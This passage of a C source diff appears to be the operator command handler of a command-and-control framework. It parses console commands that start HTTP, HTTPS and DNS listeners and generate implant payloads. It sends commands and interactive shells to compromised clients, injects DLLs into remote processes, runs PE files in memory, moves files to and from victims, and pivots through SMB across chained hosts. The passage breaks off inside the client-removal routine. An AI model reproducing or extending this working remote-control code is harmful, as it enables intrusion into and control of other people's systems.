+    cmd_printf("  execmem_id <id> <path> [args]            - Exec PE in memory (auto-resolve port/level)\n");
+    cmd_printf("  generate <transport> <level> <ip> <port> <name_listener> - Build client\n");
+    cmd_printf("  generate smb <level> <father_ip> <father_id> <name_listener> - Build SMB client (multi-level only)\n");
+    cmd_printf("  profile_reload                        - Get current profile from %s\n", PROFILE_CONF_PATH);
+    cmd_printf("  profile                               - Show current profile from memory\n");
+    cmd_printf("  profile_init                          - Create default %s\n", PROFILE_CONF_PATH);
+    cmd_printf("  disconnect_client <id>                 - Force disconnect a client\n");
+    cmd_printf("  remove_client <id>                    - Remove client from list\n");
+    cmd_printf("  exit                                  - Exit\n");
+    cmd_printf("  help                                  - This help\n");
+}
+
+/* =========================================================================
+ * handle_command
+ *
+ * Runs a single operator command. Used by both the interactive prompt
+ * and the control socket (via the task queue worker pool).
+ * Output goes to cmd_printf which writes to a thread-local stream
+ * when called from a worker, or to stdout from the main thread.
+ * Must be thread-safe (use per-resource locks, not a global mutex).
+ * ====================================================================== */
+static void handle_command(const char *command) {
+    if (strncmp(command, "start", 5) == 0) {
+        char lname[32] = {0}, proto[32] = {0};
+        int  port = 0;
+        int sn = sscanf(command, "start %31s %31s %d", lname, proto, &port);
+        if (strcmp(proto, "smb") == 0) {
+            cmd_printf("[ERROR] SMB listeners run on clients only (use stlistener)\n");
+        } else if (sn == 3) {
+            profile_reload();
+            if (strcmp(proto, "http") == 0)
+                http_server_set_paths(g_profile.http_path_data,
+                                      g_profile.http_path_hs);
+            else if (strcmp(proto, "https") == 0)
+                https_server_set_paths(g_profile.http_path_data,
+                                       g_profile.http_path_hs);
+            else if (strcmp(proto, "dns") == 0)
+                dns_server_set_domain(g_profile.dns_domain);
+            if (start_listen_on_port(lname, proto, port, &g_profile) != 0)
+                cmd_printf("Failed to start listener\n");
+            else {
+                char ev[128];
+                snprintf(ev, sizeof(ev), "listener_started:%s:%s:%d", lname, proto, port);
+                ctrl_push_event(ev);
+            }
+        } else {
+            cmd_printf("Usage: start <name> <proto> <port>\n");
+        }
+    } else if (strncmp(command, "stop ", 5) == 0 && strncmp(command, "stop_", 5) != 0) {
+        char stop_name[32];
+        if (sscanf(command, "stop %31s", stop_name) == 1) {
+            stop_listen_on_port(stop_name);
+            char ev[128];
+            snprintf(ev, sizeof(ev), "listener_stopped:%s", stop_name);
+            ctrl_push_event(ev);
+        } else {
+            cmd_printf("Usage: stop <name>\n");
+        }
+
+    } else if (strcmp(command, "list") == 0) {
+        list_listeners();
+
+    } else if (strcmp(command, "clients") == 0) {
+        list_clients();
+
+    } else if (strncmp(command, "send", 4) == 0) {
+        int  port, level;
+        char target_id[ID_LEN] = {0};
+        char *rest = (char *)command + 4;
+        while (*rest == ' ') rest++;
+        port = strtol(rest, &rest, 10);
+        while (*rest == ' ') rest++;
+        level = strtol(rest, &rest, 10);
+        while (*rest == ' ') rest++;
+        int id_len = 0;
+        while (id_len < ID_LEN-1 && *rest && *rest != ' ')
+            target_id[id_len++] = *rest++;
+        target_id[id_len] = '\0';
+        while (*rest == ' ') rest++;
+        if (port && level && *rest) {
+            send_command_to_client(port, level, target_id, rest);
+            char ev[512];
+            snprintf(ev, sizeof(ev), "command_sent:%s:%s", target_id, rest);
+            ctrl_push_event(ev);
+        } else
+            cmd_printf("Usage: send <port> <level> <id> <cmd>\n");
+
+    } else if (strncmp(command, "shell", 5) == 0 && strncmp(command, "shell_dll", 9) != 0) {
+        int  port, level;
+        char id[ID_LEN];
+        if (sscanf(command, "shell %d %d %40s",
+                    &port, &level, id) == 3) {
+            char ev[128];
+            snprintf(ev, sizeof(ev), "shell_opened:%s", id);
+            ctrl_push_event(ev);
+            interactive_shell(port, level, id);
+            snprintf(ev, sizeof(ev), "shell_closed:%s", id);
+            ctrl_push_event(ev);
+        }
+
+    } else if (strncmp(command, "shell_dll", 9) == 0) {
+        int  port, pid, level;
+        char dll_path[256];
+        if (sscanf(command, "shell_dll %d %d %255s %d",
+                    &port, &pid, dll_path, &level) == 4) {
+            send_dll_to_client(port, pid, dll_path, level);
+            char ev[512];
+            snprintf(ev, sizeof(ev), "dll_injected:%d:%s", pid, dll_path);
+            ctrl_push_event(ev);
+        }
+
+    } else if (strncmp(command, "stlistener", 10) == 0) {
+        int  port, level, listener_port = 0;
+        char transport_type[16] = {0};
+        char name[32] = {0};
+        char id[ID_LEN] = {0};
+        int n = sscanf(command,
+                    "stlistener %d %d %40s %31s %d %15s",
+                    &port, &level, id, name,
+                    &listener_port, transport_type);
+        if (n == 6) {
+            send_start_listener_to_client(port, level, id, listener_port, transport_type, name);
+            char ev[256];
+            snprintf(ev, sizeof(ev), "remote_listener_started:%s:%s:%s:%d", id, name, transport_type, listener_port);
+            ctrl_push_event(ev);
+        } else if (n == 4 && strcmp(name, "smb") != 0) {
+            char maybe_proto[16] = {0};
+            if (sscanf(command, "stlistener %*d %*d %*s %*s %15s", maybe_proto) == 1
+                && strcmp(maybe_proto, "smb") == 0) {
+                send_start_listener_to_client(port, level, id, 445, "smb", name);
+                char ev[256];
+                snprintf(ev, sizeof(ev), "remote_listener_started:%s:%s:smb:445", id, name);
+                ctrl_push_event(ev);
+            } else {
+                cmd_printf("Usage: stlistener <port> <level> <id> <name> <lport> <proto>\n");
+                cmd_printf("       stlistener <port> <level> <id> <name> smb\n");
+            }
+        } else {
+            cmd_printf("Usage: stlistener <port> <level> <id> <name> <lport> <proto>\n");
+            cmd_printf("       stlistener <port> <level> <id> <name> smb\n");
+        }
+
+    } else if (strncmp(command, "stop_listener", 13) == 0) {
+        int  port, level;
+        char id[ID_LEN] = {0};
+        char name[32] = {0};
+        if (sscanf(command, "stop_listener %d %d %40s %31s",
+                    &port, &level, id, name) == 4) {
+            send_stop_listener_to_client(port, level, id, name);
+            char ev[256];
+            snprintf(ev, sizeof(ev), "remote_listener_stopped:%s:%s", id, name);
+            ctrl_push_event(ev);
+        } else {
+            cmd_printf("Usage: stop_listener <port> <level> <id> <name>\n");
+        }
+
+    } else if (strncmp(command, "listlisteners", 13) == 0) {
+        char client_id[ID_LEN];
+        int  level, port;
+        if (sscanf(command, "listlisteners %d %d %40s",
+                    &port, &level, client_id) == 3)
+            send_req_listeners(port, level, client_id);
+        else
+            cmd_printf("Usage: listlisteners <port> <level> <id>\n");
+
+    } else if (strncmp(command, "listroutes", 10) == 0) {
+        char client_id[ID_LEN];
+        int  level, port;
+        if (sscanf(command, "listroutes %d %d %40s",
+                    &port, &level, client_id) == 3)
+            send_req_routes(port, level, client_id);
+        else
+            cmd_printf("Usage: listroutes <port> <level> <id>\n");
+
+    } else if (strncmp(command, "uploads", 7) == 0) {
+        int  port = 0, level = 0;
+        char id[ID_LEN] = {0};
+        char lpath[512] = {0};
+        char rpath[512] = {0};
+
+        char *rest = (char *)command + 7;
+        while (*rest == ' ') rest++;
+        port = (int)strtol(rest, &rest, 10);
+        while (*rest == ' ') rest++;
+        level = (int)strtol(rest, &rest, 10);
+        while (*rest == ' ') rest++;
+
+        int i = 0;
+        while (*rest && *rest != ' ' && i < ID_LEN - 1)
+            id[i++] = *rest++;
+        id[i] = '\0';
+        while (*rest == ' ') rest++;
+
+        int li = 0;
+        if (*rest == '\'') {
+            rest++;
+            while (*rest && *rest != '\'' && li < 511) lpath[li++] = *rest++;
+            if (*rest == '\'') rest++;
+        } else {
+            while (*rest && *rest != ' ' && li < 511) lpath[li++] = *rest++;
+        }
+        lpath[li] = '\0';
+        while (*rest == ' ') rest++;
+
+        int ri = 0;
+        if (*rest == '\'') {
+            rest++;
+            while (*rest && *rest != '\'' && ri < 511) rpath[ri++] = *rest++;
+            if (*rest == '\'') rest++;
+        } else {
+            while (*rest && *rest != ' ' && ri < 511) rpath[ri++] = *rest++;
+        }
+        rpath[ri] = '\0';
+
+        if (port && level && id[0] && lpath[0] && rpath[0]) {
+            send_file_to_client(port, level, id, lpath, rpath);
+            char ev[1024];
+            snprintf(ev, sizeof(ev), "file_upload:%s:%s->%s", id, lpath, rpath);
+            ctrl_push_event(ev);
+        } else
+            cmd_printf("Usage: uploads <port> <level> <id> <local_path> <remote_path>\n");
+    } else if (strncmp(command, "downloads", 9) == 0) {
+        int  port = 0, level = 0;
+        char id[ID_LEN] = {0};
+        char rpath[512] = {0};
+        char lpath[512] = {0};
+
+        char *rest = (char *)command + 9;
+        while (*rest == ' ') rest++;
+        port = (int)strtol(rest, &rest, 10);
+        while (*rest == ' ') rest++;
+        level = (int)strtol(rest, &rest, 10);
+        while (*rest == ' ') rest++;
+
+        int i = 0;
+        while (*rest && *rest != ' ' && i < ID_LEN - 1)
+            id[i++] = *rest++;
+        id[i] = '\0';
+        while (*rest == ' ') rest++;
+
+        int ri = 0;
+        if (*rest == '\'') {
+            rest++;
+            while (*rest && *rest != '\'' && ri < 511) rpath[ri++] = *rest++;
+            if (*rest == '\'') rest++;
+        } else {
+            while (*rest && *rest != ' ' && ri < 511) rpath[ri++] = *rest++;
+        }
+        rpath[ri] = '\0';
+        while (*rest == ' ') rest++;
+
+        int li = 0;
+        if (*rest == '\'') {
+            rest++;
+            while (*rest && *rest != '\'' && li < 511) lpath[li++] = *rest++;
+            if (*rest == '\'') rest++;
+        } else {
+            while (*rest && *rest != ' ' && li < 511) lpath[li++] = *rest++;
+        }
+        lpath[li] = '\0';
+
+        if (port && level && id[0] && rpath[0] && lpath[0]) {
+            send_file_download_request(port, level, id, rpath, lpath);
+            char ev[1024];
+            snprintf(ev, sizeof(ev), "file_download:%s:%s->%s", id, rpath, lpath);
+            ctrl_push_event(ev);
+        } else
+            cmd_printf("Usage: downloads <port> <level> <id> <remote_path> <local_path>\n");
+    } else if (strncmp(command, "execmem_id ", 11) == 0) {
+        /* execmem_id <id> <local_path> [args]
+         * Like execmem but resolves port/level from the client ID,
+         * same as 'exec' does for regular commands. Used by the
+         * teamserver so it does not need to know port/level. */
+        char em_target_id[ID_LEN] = {0};
+        char em_lpath[512] = {0};
+        char *em_rest = (char *)command + 11;
+        while (*em_rest == ' ') em_rest++;
+
+        int em_ei = 0;
+        while (em_ei < ID_LEN-1 && *em_rest && *em_rest != ' ')
+            em_target_id[em_ei++] = *em_rest++;
+        em_target_id[em_ei] = '\0';
+        while (*em_rest == ' ') em_rest++;
+
+        int em_li = 0;
+        if (*em_rest == '\'') {
+            em_rest++;
+            while (*em_rest && *em_rest != '\'' && em_li < 511) em_lpath[em_li++] = *em_rest++;
+            if (*em_rest == '\'') em_rest++;
+        } else {
+            while (*em_rest && *em_rest != ' ' && em_li < 511) em_lpath[em_li++] = *em_rest++;
+        }
+        em_lpath[em_li] = '\0';
+        while (*em_rest == ' ') em_rest++;
+
+        if (!em_target_id[0] || !em_lpath[0]) {
+            cmd_printf("Usage: execmem_id <id> <local_path> [args]\n");
+        } else {
+            CLIENT *target = return_client_by_id(em_target_id);
+            if (!target) {
+                cmd_printf("[ERROR] Client %s not found\n", em_target_id);
+            } else {
+                int level = target->level;
+                CLIENT *hop = target;
+                while (hop && hop->level > 1)
+                    hop = return_client_by_id(hop->father);
+
+                if (!hop) {
+                    cmd_printf("[ERROR] Cannot resolve L1 hop for %s\n", em_target_id);
+                } else {
+                    ListeningSocket *ls = head_listeners;
+                    while (ls && ls->client != hop) ls = ls->next;
+                    if (!ls) {
+                        cmd_printf("[ERROR] No listener found for client\n");
+                    } else {
+                        cmd_printf("[EXEC] execmem_id  id=%s  port=%d level=%d  path=%s\n",
+                                   em_target_id, ls->port, level, em_lpath);
+                        send_exec_memory(ls->port, level, em_target_id,
+                                         em_lpath, em_rest[0] ? em_rest : NULL);
+                        char em_ev[1024];
+                        snprintf(em_ev, sizeof(em_ev), "exec_memory:%s:%s", em_target_id, em_lpath);
+                        ctrl_push_event(em_ev);
+                    }
+                }
+            }
+        }
+    } else if (strncmp(command, "execmem", 7) == 0) {
+        int  port = 0, level = 0;
+        char id[ID_LEN] = {0};
+        char lpath[512] = {0};
+
+        char *rest = (char *)command + 7;
+        while (*rest == ' ') rest++;
+        port = (int)strtol(rest, &rest, 10);
+        while (*rest == ' ') rest++;
+        level = (int)strtol(rest, &rest, 10);
+        while (*rest == ' ') rest++;
+
+        int i = 0;
+        while (*rest && *rest != ' ' && i < ID_LEN - 1)
+            id[i++] = *rest++;
+        id[i] = '\0';
+        while (*rest == ' ') rest++;
+
+        int li = 0;
+        if (*rest == '\'') {
+            rest++;
+            while (*rest && *rest != '\'' && li < 511) lpath[li++] = *rest++;
+            if (*rest == '\'') rest++;
+        } else {
+            while (*rest && *rest != ' ' && li < 511) lpath[li++] = *rest++;
+        }
+        lpath[li] = '\0';
+        while (*rest == ' ') rest++;
+
+        if (port && level && id[0] && lpath[0]) {
+            send_exec_memory(port, level, id, lpath, *rest ? rest : NULL);
+            char ev[1024];
+            snprintf(ev, sizeof(ev), "exec_memory:%s:%s", id, lpath);
+            ctrl_push_event(ev);
+        } else
+            cmd_printf("Usage: execmem <port> <level> <id> <local_path> [args]\n");
+    } else if (strncmp(command, "generate", 8) == 0) {
+        char transport[16] = {0};
+        char ip[256] = {0};
+        char father_id[ID_LEN] = {0};
+        int level = 0, port = 0;
+
+        char listener_name[32] = {0};
+        int n = sscanf(command, "generate %15s %d %255s %d %40s %31s",
+                       transport, &level, ip, &port, father_id, listener_name);
+        int is_smb = (strcmp(transport, "smb") == 0);
+
+        /* for L1 with 5 tokens the sscanf puts listener_name into father_id
+           (the 5th slot) and listener_name stays empty -- fix it here */
+        if (n == 5 && level == 1 && !is_smb) {
+            strncpy(listener_name, father_id, sizeof(listener_name) - 1);
+            listener_name[sizeof(listener_name) - 1] = '\0';
+            father_id[0] = '\0';
+        }
+
+        if (is_smb && level <= 1) {
+            cmd_printf("[ERROR] SMB is multi-level only (level >= 2)\n");
+            cmd_printf("Usage: generate smb <level> <father_ip> <father_id>\n");
+
+        } else if (is_smb && n < 3) {
+            cmd_printf("Usage: generate smb <level> <father_ip> <father_id>\n");
+
+        } else if (is_smb) {
+            char re_fid[ID_LEN] = {0};
+            sscanf(command, "generate %*s %*d %*s %40s %31s", re_fid, listener_name);
+            strncpy(father_id, re_fid, sizeof(father_id) - 1);
+            port = 445;
+
+            if (!father_id[0]) {
+                cmd_printf("Usage: generate smb <level> <father_ip> <father_id> <listener_name>\n");
+            } else {
+                profile_reload();
+                malleable_profile_t prof = g_profile;
+                int found_father = 0;
+                pthread_mutex_lock(&clients_collection_mutex);
+                for (int i = 0; i < MAX_CLIENTS; i++) {
+                    if (clients[i] && clients[i]->id &&
+                        strcmp(clients[i]->id, father_id) == 0) {
+                        RemoteListener *rl = clients[i]->remote_listeners;
+                        while (rl) {
+                            if (strcmp(rl->name, listener_name) == 0) {
+                                prof = rl->profile;
+                                cmd_printf("[GENERATE] using listener profile \"%s\" from %s\n",
+                                       listener_name, father_id);
+                                found_father = 1;
+                                break;
+                            }
+                            rl = rl->next;
+                        }
+                        if (!found_father && clients[i]->profile_received) {
+                            prof = clients[i]->profile;
+                            cmd_printf("[WARN] no listener \"%s\" for %s, fallback to 0x50 profile\n",
+                                   listener_name, father_id);
+                            found_father = 1;
+                        }
+                        break;
+                    }
+                }
+                pthread_mutex_unlock(&clients_collection_mutex);
+                if (!found_father)
+                    cmd_printf("[WARN] father %s not found, using current profile\n",
+                           father_id);
+
+                if (strcmp(transport, "dns") == 0 &&
+                    (prof.dns_domain[0] == '\0' ||
+                     strcmp(prof.dns_domain, "c2.example.com") == 0))
+                    cmd_printf("[WARN] DNS domain not set in %s\n", PROFILE_CONF_PATH);
+
+                profile_dump(&prof);
+                generate_client(transport, level, "0.0.0.0", 0, ip, port, listener_name, &prof);
+                char ev[256];
+                snprintf(ev, sizeof(ev), "payload_generated:%s:level=%d:%s:%d", transport, level, ip, port);
+                ctrl_push_event(ev);
+            }
+
+        } else if (n < 4) {
+            cmd_printf("Usage:\n");
+            cmd_printf("  generate <transport> <level> <ip> <port> <listener_name>\n");
+            cmd_printf("  generate <transport> <level> <father_ip> <father_port> <father_id> <listener_name>\n");
+            cmd_printf("  generate smb <level> <father_ip> <father_id> <listener_name>\n");
+            cmd_printf("Examples:\n");
+            cmd_printf("  generate https 1 192.168.1.100 8080\n");
+            cmd_printf("  generate https 2 192.168.1.50 4447 father_id\n");
+            cmd_printf("  generate smb 2 192.168.1.50 father_id\n");
+            cmd_printf("\nProfile loaded from %s (edit before generate)\n", PROFILE_CONF_PATH);
+
+        } else {
+            profile_reload();
+            malleable_profile_t prof = g_profile;
+
+            if (level == 1) {
+                ListeningSocket *found = NULL;
+                pthread_mutex_lock(&list_mutex);
+                ListeningSocket *ls = head_listeners;
+                while (ls) {
+                    if (strcmp(ls->name, listener_name) == 0 && ls->active) {
+                        found = ls;
+                        break;
+                    }
+                    ls = ls->next;
+                }
+                pthread_mutex_unlock(&list_mutex);
+                if (found) {
+                    prof = found->profile;
+                    cmd_printf("[GENERATE] using profile from listener \"%s\"\n", listener_name);
+                } else
+                    cmd_printf("[WARN] no active listener \"%s\", using current profile\n",
+                           listener_name);
+            } else {
+                if (father_id[0]) {
+                    int found_father = 0;
+                    pthread_mutex_lock(&clients_collection_mutex);
+                    for (int i = 0; i < MAX_CLIENTS; i++) {
+                        if (clients[i] && clients[i]->id &&
+                            strcmp(clients[i]->id, father_id) == 0) {
+                            RemoteListener *rl = clients[i]->remote_listeners;
+                            while (rl) {
+                                if (strcmp(rl->name, listener_name) == 0) {
+                                    prof = rl->profile;
+                                    cmd_printf("[GENERATE] using listener profile \"%s\" from %s\n",
+                                           listener_name, father_id);
+                                    found_father = 1;
+                                    break;
+                                }
+                                rl = rl->next;
+                            }
+                            if (!found_father && clients[i]->profile_received) {
+                                prof = clients[i]->profile;
+                                cmd_printf("[WARN] no listener \"%s\" for %s, fallback to 0x50 profile\n",
+                                       listener_name, father_id);
+                                found_father = 1;
+                            }
+                            break;
+                        }
+                    }
+                    pthread_mutex_unlock(&clients_collection_mutex);
+                    if (!found_father)
+                        cmd_printf("[WARN] father %s not found, using current profile\n",
+                               father_id);
+                } else
+                    cmd_printf("[WARN] no father_id given for L%d, using current profile\n",
+                           level);
+            }
+
+            if (strcmp(transport, "dns") == 0 &&
+                (prof.dns_domain[0] == '\0' ||
+                 strcmp(prof.dns_domain, "c2.example.com") == 0))
+                cmd_printf("[WARN] DNS domain not set in %s\n", PROFILE_CONF_PATH);
+
+            profile_dump(&prof);
+
+            if (level == 1)
+                generate_client(transport, level, ip, port, "0.0.0.0", 0, listener_name, &prof);
+            else
+                generate_client(transport, level, "0.0.0.0", 0, ip, port, listener_name, &prof);
+            char ev[256];
+            snprintf(ev, sizeof(ev), "payload_generated:%s:level=%d:%s:%d", transport, level, ip, port);
+            ctrl_push_event(ev);
+        }
+    } else if (strcmp(command, "profile_init") == 0) {
+        profile_save_default(PROFILE_CONF_PATH);
+
+    } else if (strcmp(command, "profile_reload") == 0) {
+        profile_reload();
+        if (g_profile_loaded)
+            profile_dump(&g_profile);
+
+    } else if (strcmp(command, "profile") == 0) {
+        if (g_profile_loaded)
+            profile_dump(&g_profile);
+        else
+            cmd_printf("[PROFILE] not loaded. Run 'profile init' to create it.\n");
+    } else if (strcmp(command, "listeners") == 0) {
+            registry_list_all();
+    } else if (strncmp(command, "exit", 4) == 0) {
+        /* exit is handled by the interactive loop, not here */
+        cmd_printf("Use the interactive terminal to exit.\n");
+
+    } else if (strncmp(command, "exec ", 5) == 0) {
+        /* exec <id> <command>
+         * Finds the client by ID, resolves the listener port
+         * automatically, and sends the command. Used by the
+         * teamserver so it does not need to know port/level. */
+        char target_id[ID_LEN] = {0};
+        char *rest = (char *)command + 5;
+        while (*rest == ' ') rest++;
+        int ei = 0;
+        while (ei < ID_LEN-1 && *rest && *rest != ' ')
+            target_id[ei++] = *rest++;
+        target_id[ei] = '\0';
+        while (*rest == ' ') rest++;
+
+        if (!*rest || !target_id[0]) {
+            cmd_printf("Usage: exec <id> <command>\n");
+        } else {
+            CLIENT *target = return_client_by_id(target_id);
+            if (!target) {
+                cmd_printf("[ERROR] Client %s not found\n", target_id);
+            } else {
+                int level = target->level;
+                /* walk up the father chain to find the level-1 hop */
+                CLIENT *hop = target;
+                while (hop && hop->level > 1)
+                    hop = return_client_by_id(hop->father);
+
+                if (!hop) {
+                    cmd_printf("[ERROR] Cannot find route to %s\n", target_id);
+                } else {
+                    /* find the listener port for this hop */
+                    int port = 0;
+                    pthread_mutex_lock(&list_mutex);
+                    ListeningSocket *ls = head_listeners;
+                    while (ls) {
+                        if (ls->occupied && ls->client == hop) {
+                            port = ls->port;
+                            break;
+                        }
+                        ls = ls->next;
+                    }
+                    pthread_mutex_unlock(&list_mutex);
+
+                    if (port)
+                        send_command_to_client(port, level, target_id, rest);
+                    else
+                        cmd_printf("[ERROR] No active listener for client\n");
+                }
+            }
+        }
+
+    } else if (strncmp(command, "disconnect_client ", 18) == 0) {
+        /* disconnect_client <id>
+         * Sends 0x04 (DISCONNECT) to the client and all its descendants.
+         * Descendants are signalled FIRST (deepest level first) while
+         * the routing path is still alive, then the target itself. */
+        const char *dc_id = command + 18;
+        while (*dc_id == ' ') dc_id++;
+        if (!*dc_id) {
+            cmd_printf("Usage: disconnect_client <id>\n");
+        } else {
+            CLIENT *target = return_client_by_id(dc_id);
+            if (!target) {
+                cmd_printf("[ERROR] Client %s not found\n", dc_id);
+            } else if (target->conn && target->trans) {
+                /* resolve L1 nexthop for routing */
+                CLIENT *nexthop = target;
+                if (target->level > 1) {
+                    CLIENT *hop = target;
+                    while (hop && hop->level > 1)
+                        hop = return_client_by_id(hop->father);
+                    if (hop) nexthop = hop;
+                }
+
+                /* --- Phase 1: collect all descendants --- */
+                /* Temporary array of descendant indices */
+                int desc_idx[MAX_CLIENTS];
+                int desc_count = 0;
+
+                pthread_mutex_lock(&clients_collection_mutex);
+                /* Mark target with a temp flag to seed the scan.
+                 * We use a simple visited array approach. */
+                int is_desc[MAX_CLIENTS];
+                memset(is_desc, 0, sizeof(is_desc));
+
+                /* find target index */
+                int target_idx = -1;
+                for (int i = 0; i < MAX_CLIENTS; ++i) {
+                    if (clients[i] && clients[i]->id &&
+                        strcmp(clients[i]->id, dc_id) == 0 &&
+                        strcmp(clients[i]->status, "active") == 0) {
+                        target_idx = i;
+                        is_desc[i] = 1;  /* seed */
+                        break;
+                    }
+                }
+
+                /* cascade: find all descendants */
+                if (target_idx >= 0) {
+                    int found_new = 1;
+                    while (found_new) {
+                        found_new = 0;
+                        for (int i = 0; i < MAX_CLIENTS; ++i) {
+                            if (!clients[i] || !clients[i]->id) continue;
+                            if (is_desc[i]) continue;  /* already found */
+                            if (strcmp(clients[i]->status, "active") != 0) continue;
+                            /* is this client's father in the desc set? */
+                            for (int j = 0; j < MAX_CLIENTS; ++j) {
+                                if (!is_desc[j] || !clients[j] || !clients[j]->id) continue;
+                                if (strcmp(clients[i]->father, clients[j]->id) == 0) {
+                                    is_desc[i] = 1;
+                                    desc_idx[desc_count++] = i;
+                                    found_new = 1;
+                                    break;
+                                }
+                            }
+                        }
+                    }
+                }
+                pthread_mutex_unlock(&clients_collection_mutex);
+
+                /* --- Phase 2: send 0x04 to descendants (deepest first) --- */
+                /* Sort by level descending so deepest children terminate first
+                 * while routing path through their parents is still alive */
+                for (int a = 0; a < desc_count - 1; ++a) {
+                    for (int b = a + 1; b < desc_count; ++b) {
+                        if (clients[desc_idx[a]]->level < clients[desc_idx[b]]->level) {
+                            int tmp = desc_idx[a];
+                            desc_idx[a] = desc_idx[b];
+                            desc_idx[b] = tmp;
+                        }
+                    }
+                }
+                for (int d = 0; d < desc_count; ++d) {
+                    CLIENT *desc = clients[desc_idx[d]];
+                    if (desc && desc->id) {
+                        cmd_printf("[DISCONNECT] Sending terminate to descendant %s (L%d)\n",
+                                   desc->id, desc->level);
+                        file_send_packet(nexthop, (desc->level > 1) ? desc : NULL,
+                                         desc->level, desc->id, "0x04", "", 0);
+                    }
+                }
+
+                /* --- Phase 3: send 0x04 to the target itself --- */
+                cmd_printf("[DISCONNECT] Sending terminate to %s\n", dc_id);
+                file_send_packet(nexthop, (target->level > 1) ? target : NULL,
+                                 target->level, dc_id, "0x04", "", 0);
+
+                /* --- Phase 4: mark all dead + push events --- */
+                pthread_mutex_lock(&clients_collection_mutex);
+                if (target_idx >= 0 && clients[target_idx]) {
+                    cmd_printf("[DISCONNECT] Target %s marked dead\n", dc_id);
+                    registry_remove_all_for_client(target_idx);
+                    clients[target_idx]->status = "dead";
+                    if (clients[target_idx]->level > 1) clients[target_idx]->conn = NULL;
+                    char ev0[256];
+                    snprintf(ev0, sizeof(ev0), "session_lost:%s", dc_id);
+                    ctrl_push_event(ev0);
+                }
+                for (int d = 0; d < desc_count; ++d) {
+                    int idx = desc_idx[d];
+                    if (clients[idx]) {
+                        cmd_printf("[DISCONNECT] Descendant %s marked dead\n",
+                                   clients[idx]->id);
+                        registry_remove_all_for_client(idx);
+                        clients[idx]->status = "dead";
+                        if (clients[idx]->level > 1) clients[idx]->conn = NULL;
+                        char ev2[256];
+                        snprintf(ev2, sizeof(ev2), "session_lost:%s", clients[idx]->id);
+                        ctrl_push_event(ev2);
+                    }
+                }
+                pthread_mutex_unlock(&clients_collection_mutex);
+            } else {
+                cmd_printf("[DISCONNECT] Client %s has no active connection\n", dc_id);
+            }
+        }
+
+    } else if (strncmp(command, "remove_client ", 14) == 0) {
+        /* remove_client <id>
+         * Send 0x04 to the client and all descendants (so processes
+         * actually terminate), then remove them from the client list. */
+        const char *rm_id = command + 14;
+        while (*rm_id == ' ') rm_id++;
+        if (!*rm_id) {
+            cmd_printf("Usage: remove_client <id>\n");
+        } else {
+            CLIENT *rm_target = return_client_by_id(rm_id);
+
+            /* --- Send 0x04 to target + descendants if still connected --- */
+            if (rm_target && rm_target->conn && rm_target->trans) {
+                CLIENT *rm_nexthop = rm_target;
+                if (rm_target->level > 1) {
+                    CLIENT *hop = rm_target;
+                    while (hop && hop->level > 1)
+                        hop = return_client_by_id(hop->father);
+                    if (hop) rm_nexthop = hop;
+                }
+
+                /* collect descendants */
+                int rm_desc[MAX_CLIENTS];
+                int rm_desc_count = 0;
+                int rm_is_desc[MAX_CLIENTS];
+                memset(rm_is_desc, 0, sizeof(rm_is_desc));
+
+                pthread_mutex_lock(&clients_collection_mutex);
+                int rm_target_idx = -1;
+                for (int i = 0; i < MAX_CLIENTS; ++i) {
+                    if (clients[i] && clients[i]->id &&
+                        strcmp(clients[i]->id, rm_id) == 0 &&
+                        strcmp(clients[i]->status, "active") == 0) {
+                        rm_target_idx = i;
+                        rm_is_desc[i] = 1;
+                        break;
+                    }
+                }
+                if (rm_target_idx >= 0) {
+                    int found_new = 1;
+                    while (found_new) {
+                        found_new = 0;
+                        for (int i = 0; i < MAX_CLIENTS; ++i) {
+                            if (!clients[i] || !clients[i]->id || rm_is_desc[i]) continue;
+                            if (strcmp(clients[i]->status, "active") != 0) continue;
+                            for (int j = 0; j < MAX_CLIENTS; ++j) {
+                                if (!rm_is_desc[j] || !clients[j] || !clients[j]->id) continue;
+                                if (strcmp(clients[i]->father, clients[j]->id) == 0) {
+                                    rm_is_desc[i] = 1;
+                                    rm_desc[rm_desc_count++] = i;
+                                    found_new = 1;
+                                    break;
+                                }
+                            }
+                        }
+                    }
+                }
+                pthread_mutex_unlock(&clients_collection_mutex);
+
+                /* send 0x04 deepest first */
+                for (int a = 0; a < rm_desc_count - 1; ++a) {
+                    for (int b = a + 1; b < rm_desc_count; ++b) {
+                        if (clients[rm_desc[a]]->level < clients[rm_desc[b]]->level) {
+                            int tmp = rm_desc[a]; rm_desc[a] = rm_desc[b]; rm_desc[b] = tmp;
+                        }
+                    }
+                }
+                for (int d = 0; d < rm_desc_count; ++d) {
+                    CLIENT *desc = clients[rm_desc[d]];
+                    if (desc && desc->id) {
+                        cmd_printf("[REMOVE] Sending terminate to descendant %s\n", desc->id);
+                        file_send_packet(rm_nexthop, (desc->level > 1) ? desc : NULL,
+                                         desc->level, desc->id, "0x04", "", 0);
+                    }
+                }
+                cmd_printf("[REMOVE] Sending terminate to %s\n", rm_id);
+                file_send_packet(rm_nexthop, (rm_target->level > 1) ? rm_target : NULL,
+                                 rm_target->level, rm_id, "0x04", "", 0);
+            }
+
+            /* --- Now remove from client list --- */
+            int found = 0;
+            pthread_mutex_lock(&clients_collection_mutex);
+
+            /* Mark target dead to seed cascade scan */
+            for (int i = 0; i < MAX_CLIENTS; ++i) {
+                if (clients[i] && clients[i]->id &&
+                    strcmp(clients[i]->id, rm_id) == 0) {
+                    clients[i]->status = "dead";
+                    break;
+                }
+            }
+            /* cascade: remove descendants */
+            {
+                int found_desc = 1;
+                while (found_desc) {
+                    found_desc = 0;
+                    for (int i = 0; i < MAX_CLIENTS; ++i) {
+                        if (!clients[i] || !clients[i]->id) continue;
+                        if (strcmp(clients[i]->status, "active") != 0) continue;
+                        int parent_dead = 0;
+                        for (int j = 0; j < MAX_CLIENTS; ++j) {
+                            if (!clients[j] || !clients[j]->id) continue;
+                            if (strcmp(clients[j]->status, "active") == 0) continue;
+                            if (strcmp(clients[i]->father, clients[j]->id) == 0) {
+                                parent_dead = 1;
+                                break;
+                            }
+                        }
+                        if (!parent_dead) continue;
+                        cmd_printf("[REMOVE] Descendant %s removed\n", clients[i]->id);
+                        registry_remove_all_for_client(i);
+                        clients[i]->conn = NULL;
+                        clients[i]->status = "dead";
+                        char ev_child[256];
+                        snprintf(ev_child, sizeof(ev_child), "session_removed:%s",
+                                 clients[i]->id);
+                        ctrl_push_event(ev_child);
+                        free_dead_client_slot(clients[i]);
+                        clients[i] = NULL;
+                        found_desc = 1;
+                    }
+                }
+            }
+
+            /* remove the target */
+            for (int i = 0; i < MAX_CLIENTS; ++i) {
